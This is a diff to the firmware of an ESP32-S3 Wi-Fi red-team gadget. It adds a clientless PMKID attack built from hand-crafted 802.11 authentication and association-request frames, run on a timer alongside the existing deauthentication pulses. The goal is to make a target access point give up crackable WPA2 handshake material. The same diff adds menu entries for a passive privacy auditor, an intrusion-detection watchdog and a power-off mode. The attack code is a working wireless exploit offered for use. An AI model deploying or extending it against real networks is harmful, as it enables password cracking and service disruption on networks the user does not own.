@@ -1,8 +1,18 @@
 /*
- * HeltecV4_RedTeam  —  v0.2
+ * HeltecV4_RedTeam  —  v0.3
  * WiFi scanner / 802.11 sniffer + PCAP / handshake+PMKID hunter / deauth /
- * beacon spam, for the Heltec WiFi LoRa 32 V4 (ESP32-S3R2).
+ * beacon spam / privacy auditor, for the Heltec WiFi LoRa 32 V4 (ESP32-S3R2).
  * One-button UI (PROG / GPIO0) + status LED (GPIO35).
+ *
+ * v0.3 adds:
+ *   - Privacy Audit: RX-only probe-request leak scanner (see PrivacyAudit.h)
+ *   - Power Off: deep-sleep/hibernate, wake on PROG (see PowerOff.h)
+ *   - Clientless PMKID: associate to the target ourselves to solicit EAPOL M1,
+ *     so PMKID capture no longer depends on a client reconnecting.
+ *
+ * NOTE: the ESP32-S3 radio is 2.4 GHz ONLY. 5 GHz APs/hotspots are invisible to
+ * scan, sniff and capture. If your phone hotspot won't show up, force it to
+ * 2.4 GHz (iPhone: "Maximize Compatibility" ON; Android: AP Band = 2.4 GHz).
  *
  * Button:  1 tap = down/next   2 taps = up/prev   3 taps = back   hold = select
  *
@@ -65,6 +75,12 @@ extern "C" int ieee80211_raw_frame_sanity_check(int32_t a, int32_t b, int32_t c)
 #endif
 #define PIN_BTN 0             // PROG button
 
+// New v0.3 modules — included AFTER the pin defines above so their #ifndef
+// fallbacks pick up our real pins.
+#include "PrivacyAudit.h"     // RX-only probe-request leak scanner
+#include "PowerOff.h"         // deep-sleep / hibernate, wake on PROG
+#include "Guardian.h"         // RX-only WIDS watchdog (deauth/evil-twin/karma)
+
 U8G2_SSD1306_128X64_NONAME_F_HW_I2C u8g2(U8G2_R0, PIN_RST);
 ButtonGestures btn(PIN_BTN);
 
@@ -73,7 +89,8 @@ ButtonGestures btn(PIN_BTN);
 Screen screen = MENU;
 
 const char* MENU_ITEMS[] = {
-  "Scan APs", "Sniff + PCAP", "Handshake/PMKID", "Deauth", "Beacon Spam", "Download PCAPs", "Wipe PCAPs", "About"
+  "Scan APs", "Sniff + PCAP", "Handshake/PMKID", "Deauth", "Beacon Spam",
+  "Privacy Audit", "Guardian", "Download PCAPs", "Wipe PCAPs", "About", "Power Off"
 };
 const int MENU_N = sizeof(MENU_ITEMS) / sizeof(MENU_ITEMS[0]);
 int menuSel = 0, menuTop = 0;
@@ -98,6 +115,13 @@ uint32_t lastHop = 0, lastDraw = 0, lastHsDeauth = 0;
 bool hsForceDeauth = true;   // pulse deauth in HS mode to force reconnects
 bool hsSaved = false;        // true once a crackable handshake has been captured + saved
 uint32_t gotAtMs = 0;        // when HS_GOT first went true (grace timer for auto-stop)
+// Clientless PMKID association attack: we associate to the target ourselves so
+// the AP emits EAPOL M1 (which carries the PMKID on APs that support it) — no
+// client needed. Injection-gated exactly like deauth (core 2.x / patched lib).
+bool     hsAssocPmkid = true;   // run the association attack alongside deauth in HS mode
+uint8_t  staMac[6] = {0};       // our STA MAC (frames use it so the AP ACKs its replies)
+uint8_t  assocStep = 0;         // 0 = send auth next, 1 = send assoc-req next
+uint32_t lastHsAssoc = 0;
 
 // deauth
 uint32_t lastDeauth = 0, deauthSent = 0;
@@ -177,8 +201,10 @@ void startCapture(CapMode m, uint8_t ch) {
   if (pcapFile) { PcapGlobalHdr gh; pcapFile.write((uint8_t*)&gh, sizeof(gh)); }
   pktCount = dropCount = eapolCount = pmkidCount = 0; hsMsgs = 0;
   hsSaved = false; gotAtMs = 0;
+  assocStep = 0; lastHsAssoc = 0;
   sniffChan = lockChan = ch;
   WiFi.mode(WIFI_STA); WiFi.disconnect();
+  esp_wifi_get_mac(WIFI_IF_STA, staMac);   // source MAC for the clientless PMKID frames
   esp_wifi_set_promiscuous(true);
   esp_wifi_set_promiscuous_rx_cb(&snifferCb);
   esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
@@ -233,6 +259,50 @@ void sendDeauth(const ApInfo& ap, int bursts) {
   memcpy(&deauthPkt[16], ap.bssid, 6);
   esp_wifi_set_channel(ap.ch, WIFI_SECOND_CHAN_NONE);
   for (int i = 0; i < bursts; i++) { esp_wifi_80211_tx(WIFI_IF_STA, deauthPkt, sizeof(deauthPkt), false); deauthSent++; }
+}
+
+// ---------------------------------------------------------------------------
+// Clientless PMKID: fake an association to the target so it sends EAPOL M1.
+// Two steps, fired on a timer: (1) open-system auth request, then (2) an
+// association request carrying a standard WPA2-PSK/CCMP RSN IE. The AP replies
+// with M1 (unicast to staMac); the sniffer catches it and scanHandshake() pulls
+// the PMKID KDE out. Source MAC = our real STA MAC so the hardware ACKs the AP,
+// which keeps many APs willing to proceed. Injection-gated like deauth: no-op
+// until the libnet80211 patch / core 2.x. Success is AP-dependent (many home
+// APs omit the PMKID entirely — then fall back to the deauth+handshake path).
+void sendAuthReq(const ApInfo& ap) {
+  uint8_t f[30]; int i = 0;
+  f[i++] = 0xB0; f[i++] = 0x00; f[i++] = 0x00; f[i++] = 0x00;   // FC: auth + duration
+  memcpy(&f[i], ap.bssid, 6); i += 6;                           // A1 = AP
+  memcpy(&f[i], staMac,   6); i += 6;                           // A2 = us
+  memcpy(&f[i], ap.bssid, 6); i += 6;                           // A3 = BSSID
+  f[i++] = 0x00; f[i++] = 0x00;                                 // seq ctrl
+  f[i++] = 0x00; f[i++] = 0x00;                                 // auth algorithm = open system
+  f[i++] = 0x01; f[i++] = 0x00;                                 // auth transaction seq = 1
+  f[i++] = 0x00; f[i++] = 0x00;                                 // status = 0
+  esp_wifi_80211_tx(WIFI_IF_STA, f, i, false);
+}
+
+void sendAssocReq(const ApInfo& ap) {
+  uint8_t f[128]; int i = 0;
+  f[i++] = 0x00; f[i++] = 0x00; f[i++] = 0x00; f[i++] = 0x00;   // FC: assoc request + duration
+  memcpy(&f[i], ap.bssid, 6); i += 6;                           // A1 = AP
+  memcpy(&f[i], staMac,   6); i += 6;                           // A2 = us
+  memcpy(&f[i], ap.bssid, 6); i += 6;                           // A3 = BSSID
+  f[i++] = 0x10; f[i++] = 0x00;                                 // seq ctrl
+  f[i++] = 0x31; f[i++] = 0x04;                                 // capability info (ESS+privacy+short slot)
+  f[i++] = 0x0a; f[i++] = 0x00;                                 // listen interval
+  uint8_t slen = ap.ssid.length(); if (slen > 32) slen = 32;    // SSID element
+  f[i++] = 0x00; f[i++] = slen; memcpy(&f[i], ap.ssid.c_str(), slen); i += slen;
+  f[i++] = 0x01; f[i++] = 0x08;                                 // supported rates
+  f[i++] = 0x82; f[i++] = 0x84; f[i++] = 0x8b; f[i++] = 0x96;
+  f[i++] = 0x24; f[i++] = 0x30; f[i++] = 0x48; f[i++] = 0x6c;
+  const uint8_t rsn[] = {                                       // RSN IE: WPA2-PSK / CCMP
+    0x30, 0x14, 0x01, 0x00, 0x00, 0x0f, 0xac, 0x04,
+    0x01, 0x00, 0x00, 0x0f, 0xac, 0x04, 0x01, 0x00,
+    0x00, 0x0f, 0xac, 0x02, 0x00, 0x00 };
+  memcpy(&f[i], rsn, sizeof(rsn)); i += sizeof(rsn);
+  esp_wifi_80211_tx(WIFI_IF_STA, f, i, false);
 }
 
 // ---------------------------------------------------------------------------
@@ -413,7 +483,7 @@ void draw() {
       ms[mi] = 0;
       snprintf(c, sizeof(c), "M:%s PMKID:%lu", mi ? ms : "-", (unsigned long)pmkidCount);
       u8g2.drawStr(0, 24, a); u8g2.drawStr(0, 36, b); u8g2.drawStr(0, 48, c);
-      u8g2.drawStr(0, 60, hsSaved ? "SAVED!  3taps=menu" : (HS_GOT ? "GOT IT!  3taps=stop" : "deauth+cap 3taps=x"));
+      u8g2.drawStr(0, 60, hsSaved ? "SAVED!  3taps=menu" : (HS_GOT ? "GOT IT!  3taps=stop" : "assoc+deauth 3tap=x"));
       break; }
     case DEAUTH: {
       u8g2.drawStr(0, 9, "DEAUTHING");
@@ -428,6 +498,12 @@ void draw() {
       snprintf(b, sizeof(b), "sent:%lu", (unsigned long)beaconSent);
       u8g2.drawStr(0, 26, a); u8g2.drawStr(0, 38, b); u8g2.drawStr(0, 60, "3taps=stop");
       break; }
+    case PRIVACY:
+      PrivacyAudit::draw(u8g2);   // module owns its own layout/fonts
+      break;
+    case GUARD:
+      Guardian::draw(u8g2);       // module owns its own layout/fonts
+      break;
     case DOWNLOAD: {
       u8g2.drawStr(0, 9, "DOWNLOAD");
       u8g2.drawStr(0, 22, "1 Join WiFi:");
@@ -465,8 +541,10 @@ void ledService() {
   switch (screen) {
     case MENU: case SCAN: case HS_PICK: case PICK_DEAUTH: case ABOUT:
       on = (now % 2000) < 60; break;                    // slow heartbeat
-    case SNIFF:
-      on = (now - lastPktFlash) < 30; break;            // flicker with traffic
+    case SNIFF: case PRIVACY:
+      on = (now - lastPktFlash) < 30 || (now % 1500) < 40; break;  // RX: flicker w/ traffic
+    case GUARD:
+      on = Guardian::ledOn(); break;                               // fast on alert, else RX flicker
     case HANDSHAKE:
       on = (now < ledEventUntil) ? true : ((now % 1000) < 40); break;
     case DEAUTH: case BEACONSPAM:
@@ -495,9 +573,12 @@ void handleInput(ButtonEvent e) {
           case 2: doScan(); screen = HS_PICK; break;
           case 3: doScan(); screen = PICK_DEAUTH; break;
           case 4: screen = BEACONSPAM; startBeacon(); break;
-          case 5: screen = DOWNLOAD; startDownload(); break;
-          case 6: screen = WIPE; break;
-          case 7: screen = ABOUT; break;
+          case 5: screen = PRIVACY; PrivacyAudit::enter(); break;
+          case 6: screen = GUARD; Guardian::enter(); break;
+          case 7: screen = DOWNLOAD; startDownload(); break;
+          case 8: screen = WIPE; break;
+          case 9: screen = ABOUT; break;
+          case 10: PowerOff::sleep(u8g2); break;   // deep sleep; wakes on PROG
         }
       }
       break;
@@ -517,6 +598,17 @@ void handleInput(ButtonEvent e) {
       else if (e == BTN_TAP2 && apSel > 0) { apSel--; if (apSel < apTop) apTop--; }
       else if (e == BTN_TAP3) screen = MENU;
       else if (e == BTN_HOLD && apCount) { deauthSent = 0; screen = DEAUTH; }
+      break;
+    case PRIVACY:
+      if (e == BTN_TAP1) PrivacyAudit::onTap1();            // scroll down
+      else if (e == BTN_TAP2) PrivacyAudit::onTap2();       // scroll up
+      else if (e == BTN_TAP3) { PrivacyAudit::exit_(); screen = MENU; }
+      break;
+    case GUARD:
+      if (e == BTN_TAP1) Guardian::onTap1();                // scroll down
+      else if (e == BTN_TAP2) Guardian::onTap2();           // scroll up
+      else if (e == BTN_HOLD) Guardian::onHold();           // enter fox-hunt on selected alert
+      else if (e == BTN_TAP3) { if (!Guardian::onTap3()) { Guardian::exit_(); screen = MENU; } }
       break;
     case SNIFF:      if (e == BTN_TAP3) { stopCapture(); screen = MENU; } break;
     case HANDSHAKE:  if (e == BTN_TAP3) { if (capturing) stopCapture(); screen = MENU; } break;
@@ -564,6 +656,14 @@ void loop() {
       sendDeauth(aps[apSel], 4);                                     // no-op until lib patch
       esp_wifi_set_channel(lockChan, WIFI_SECOND_CHAN_NONE);
     }
+    // Clientless PMKID: alternate auth-req / assoc-req at a brisk cadence to make
+    // the AP emit M1 without waiting on a real client. Also injection-gated.
+    if (hsAssocPmkid && !HS_GOT && millis() - lastHsAssoc > 600) {
+      lastHsAssoc = millis();
+      if (assocStep == 0) { sendAuthReq(aps[apSel]);  assocStep = 1; }
+      else                { sendAssocReq(aps[apSel]); assocStep = 0; }
+      esp_wifi_set_channel(lockChan, WIFI_SECOND_CHAN_NONE);
+    }
     // Auto-stop: once we have a crackable set, wait a short grace window for any
     // stragglers, then close the pcap. More frames don't improve the crack.
     if (HS_GOT && !hsSaved) {
@@ -571,6 +671,8 @@ void loop() {
       else if (millis() - gotAtMs > 2000) { stopCapture(); hsSaved = true; }
     }
   }
+  if (screen == PRIVACY) PrivacyAudit::loop();   // channel hop + age out stale clients
+  if (screen == GUARD)   Guardian::loop();       // sweep + promote pending alerts
   if (screen == DEAUTH && millis() - lastDeauth > 100) { lastDeauth = millis(); sendDeauth(aps[apSel], 8); }
   if (screen == BEACONSPAM && millis() - lastBeacon > 10) {
     lastBeacon = millis();
